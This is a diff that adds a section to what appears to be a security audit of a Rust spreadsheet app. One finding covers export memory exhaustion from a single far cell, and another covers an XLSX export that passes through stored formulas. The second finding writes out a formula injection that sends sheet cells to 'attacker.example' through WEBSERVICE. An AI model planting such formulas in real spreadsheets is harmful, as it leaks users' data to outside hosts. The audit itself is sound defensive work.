@@ -23,6 +23,7 @@ Counted on 2026-12-01, from the sections below.
 | Step | High | Medium | Low | Info |
 | :-- | :-- | :-- | :-- | :-- |
 | 1. Prose | 0 | 2 | 0 | 1 |
+| 2. Trame | 0 | 1 | 1 | 0 |
 
 ## Step 1: Prose
 
@@ -111,3 +112,65 @@ Counted on 2026-12-01, from the sections below.
   dropped and reported.
 - **Native file:** `docfile.rs` reads the header through `read_ambre_plaintext_as` and imports
   through the snapshot path of the schema.
+
+## Step 2: Trame
+
+**Read:** `ambre-trame/src/logic/clipboard.rs` (25 to 199), `interop.rs` (307 to 330, 445 to
+585), `xlsx.rs` (33 to 90, 985 to 1068), `print.rs` (150 to 195, 400 to 470), `cells.rs` (20 to 95,
+205 to 230); `model/axis.rs` (226 to 420), `model/sheet_index.rs` (by search), `model/line.rs`
+(whole); `ambre-core/src/index.rs` (551 to 600).
+
+Trame has no paste of HTML. A paste reads the private payload (`W412`) or the plain text (`W414`).
+The CSV export that a desktop spreadsheet runs is `W439`.
+
+### W464 -- medium -- One far cell sizes the dense grid of a CSV export and the pages of a PDF export
+
+- **Where:** `crates/ambre-trame/src/logic/interop.rs:527-548` (`used_extent`), `:466-526`
+  (`csv_write_request`, one string per cell of the rectangle); `crates/ambre-trame/src/logic/print.rs:411-422`
+  (`print_extent`, which also takes each style and merge key), `:150-191` (`paginate`);
+  `crates/ambre-trame/src/model/axis.rs:321-380` (`build`, no cap on the count of lines).
+- **Rule:** no row found that bounds the cells of an export.
+- **Path:**
+  1. Mallory, a writer, appends R row elements and C column elements to the line lists of a sheet.
+     The bytes grow as R plus C. Mallory writes one value, or one style, at the last row and the
+     last column.
+  2. An honest member exports the sheet to CSV. `used_extent` answers that corner, and
+     `csv_write_request` builds R times C strings in one call on the Logic thread, then formats
+     each one.
+  3. A PDF export of the same sheet cuts R times C cells into pages. The slices are paced, but the
+     recorder keeps every page until the converter writes the file.
+- **Not read:** whether a later stage of the index caps the lines at `TOTAL_ROWS` (100 000) and
+  `TOTAL_COLS` (1 000); the size of an empty recorded page. With those caps, the CSV rectangle
+  still holds 100 million strings.
+- **Impact:** the Logic thread stalls or runs out of memory on an export of a sheet that shows one
+  value.
+- **Fix:** write a CSV row by row from the cells that hold a value, in slices. Cap the cells and
+  the pages of one export, and report the cut.
+
+### W465 -- low -- The XLSX export writes any Excel formula that a peer stores behind the verbatim marker
+
+- **Where:** `crates/ambre-trame/src/logic/xlsx.rs:33` (`VERBATIM_MARKER` is `\0`), `:61-65`
+  (`verbatim_formula`), `:998-1005` (the export writes it "byte for byte");
+  `crates/ambre-trame/src/logic/cells.rs:39-45` (the cell shows the text without the marker).
+- **Rule:** `TRAME-IO-011` keeps a formula that an import could not run. No row states who may
+  write the marker.
+- **Path:** Mallory writes a cell whose stored text is the marker, then
+  `=WEBSERVICE("https://attacker.example/?"&A1)`. Trame shows that text as a value and runs
+  nothing. An honest member exports the workbook to XLSX and opens the file in a desktop
+  spreadsheet, which runs the formula once editing is enabled.
+- **Not read:** the formula checks of `ambre-xlsx`, beyond its length cap
+  (`crates/ambre-xlsx/src/formula.rs:43`).
+- **Impact:** the desktop spreadsheet of the victim sends the cells of the sheet to an address of
+  the attacker, behind the prompts of that program. `W439` is the CSV form of the same class.
+- **Fix:** keep the verbatim marker only on cells that the import wrote, for example in a register
+  that the import signs. Refuse, at the export, a function that reaches the network.
+
+### Checked and found sound
+
+- **Text paste:** each field becomes a cell; the count of cells grows with the bytes
+  (`clipboard.rs:80-112`). `materialize` refuses a cell past 10 000 lines beyond the high-water mark
+  (`cells.rs:205-215`). `Pos` plus `Len` saturates (`ambre-core/src/index.rs:551-557`).
+- **CSV file name:** the sheet name is cleaned and bounded (`interop.rs:504-511`).
+- **Hiding registers:** a register that does not parse is refused whole (`axis.rs:238-244`); a
+  duplicate line identifier is shown once (`axis.rs:333-357`).
+- **XLSX widths and heights:** a key that names no line is skipped (`xlsx.rs:1028-1066`).
